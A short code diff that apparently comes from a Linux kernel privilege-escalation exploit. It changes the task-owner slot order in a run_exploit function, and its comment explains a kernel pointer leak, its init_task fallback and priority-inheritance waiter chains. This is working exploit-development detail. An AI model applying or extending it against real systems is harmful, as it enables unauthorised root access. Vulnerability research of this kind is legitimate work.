@@ -1,0 +1,23 @@
+--- a/src/core/main.c
++++ b/src/core/main.c
+@@ -5752,8 +5752,18 @@ int run_exploit(int argc, char **argv) {
+       set_route_owners(0, 0);
+       pr_info("W2 owners: %d fresh tasks from the pool\n", g_owner_count);
+     } else {
+-      set_route_owners((uintptr_t)SLIDE_INIT_TASK,
+-                       g_child_task ? g_child_task : (uintptr_t)SLIDE_INIT_TASK);
++      /* SLOT 0 IS THE ONE THAT GETS WALKED (patch 0021).
++       *
++       * W1 runs as (leaked current, init_task).  When the perf leak fails,
++       * g_leaked_current is 0 and util.c falls back to init_task for slot 0 --
++       * so W1 itself boosts init_task.  Asking for init_task again here then
++       * walks a task whose pi_waiters / pi_blocked_on still point at W1's
++       * waiter, which is the documented +0xfa8 family and the reason W2
++       * attempts 2..15 can never recover after attempt 1 misses.
++       * The child task is never a W1 owner, so give it slot 0 and demote
++       * init_task to slot 1 (untouched when the leak succeeded). */
++      set_route_owners(g_child_task ? g_child_task : (uintptr_t)SLIDE_INIT_TASK,
++                       (uintptr_t)SLIDE_INIT_TASK);
+     }
+     g_w2_second_scope = 1;
+     /* Let the verifier read the child's caps, which is the parent-side verdict
